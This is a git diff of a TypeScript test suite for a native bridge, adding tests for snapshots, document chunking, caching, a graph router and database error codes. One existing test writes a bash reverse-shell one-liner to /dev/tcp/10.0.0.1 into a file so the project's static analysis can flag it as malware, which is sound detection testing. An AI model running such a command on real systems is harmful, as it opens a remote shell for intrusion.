@@ -114,7 +114,7 @@ describe('Native Communication Integration (TS <-> RS)', () => {
     fs.writeFileSync(malwareFile, "bash -i >& /dev/tcp/10.0.0.1/8080 0>&1")
 
     const findings = await staticAnalysis([tmpDir])
-    expect(findings.some(f => f.finding_type.includes('malware'))).toBe(true)
+    expect(findings.some(f => f.findingType.includes('malware'))).toBe(true)
     expect(findings.some(f => f.description.toLowerCase().includes('reverse shell'))).toBe(true)
   })
 
@@ -216,5 +216,85 @@ describe('Native Communication Integration (TS <-> RS)', () => {
     expect(history[0]).toHaveProperty('id')
     expect(history[0]).toHaveProperty('message')
     console.log(`Native Git History: Last commit - ${history[0].message}`)
+  })
+
+  it('should take and list snapshots natively', async () => {
+    if (!isNativeAvailable()) return
+
+    const { snapshotTake, snapshotList, snapshotDelete } = await import('../../src/infrastructure/adapters/bridge.js')
+    
+    const testFile = path.join(tmpDir, 'to_backup.txt')
+    fs.writeFileSync(testFile, 'initial content for snapshot')
+
+    const snapshot = await snapshotTake(testFile, 'test backup')
+    expect(snapshot).toHaveProperty('id')
+    expect(snapshot.reason).toBe('test backup')
+
+    const list = await snapshotList()
+    expect(list.some(s => s.id === snapshot.id)).toBe(true)
+
+    await snapshotDelete(snapshot.id)
+    const listAfter = await snapshotList()
+    expect(listAfter.some(s => s.id === snapshot.id)).toBe(false)
+  })
+
+  it('should chunk documents natively with high performance', () => {
+    if (!isNativeAvailable()) return
+
+    const { chunkDocumentNative } = require('../../src/infrastructure/adapters/bridge.js')
+    const content = 'Line 1\nLine 2\nLine 3\nLine 4\nLine 5\nLine 6\nLine 7\nLine 8'
+    
+    // Chunking with small maxTokens to force multiple chunks
+    const chunks = chunkDocumentNative(content, 'doc-id', 10, 2, 'txt', { category: 'test' })
+    
+    expect(chunks.length).toBeGreaterThan(0)
+    expect(chunks[0]).toHaveProperty('content')
+    expect(chunks[0].metadata.category).toBe('test')
+  })
+
+  it('should manage memory cache natively', () => {
+    if (!isNativeAvailable()) return
+
+    const { cacheSetFile, cacheGetFile, cacheClear } = require('../../src/infrastructure/adapters/bridge.js')
+    
+    const cachePath = '/virtual/test/file.ts'
+    const content = 'export const cached = true;'
+    
+    cacheSetFile(cachePath, content, 60)
+    const retrieved = cacheGetFile(cachePath)
+    expect(retrieved).toBe(content)
+
+    cacheClear()
+    const afterClear = cacheGetFile(cachePath)
+    expect(afterClear).toBeNull()
+  })
+
+  it('should use the Native Router for graph-based queries', async () => {
+    if (!isNativeAvailable()) return
+
+    const { createNativeRouter } = await import('../../src/infrastructure/adapters/bridge.js')
+    const router = createNativeRouter()
+    
+    // Refreshing graph with the tmpDir
+    await router.refresh_graph([tmpDir])
+    
+    // Attempting a route (might return empty if no files are meaningful yet, but shouldn't throw)
+    const paths = router.route('where is the secret?', 5)
+    expect(Array.isArray(paths)).toBe(true)
+  })
+
+  it('should report UE codes on native database errors', async () => {
+    if (!isNativeAvailable()) return
+
+    const { dbExecuteQuery } = await import('../../src/infrastructure/adapters/bridge.js')
+    
+    try {
+      // Intentional syntax error in SQL
+      await dbExecuteQuery('SELECT * FROM definitely_not_existing_table_999 WHERE x = ;')
+      fail('Should have failed')
+    } catch (error: any) {
+      expect(error.message).toContain('[UE-03000008]')
+      expect(error.message).toContain('Database query failed')
+    }
   })
 })
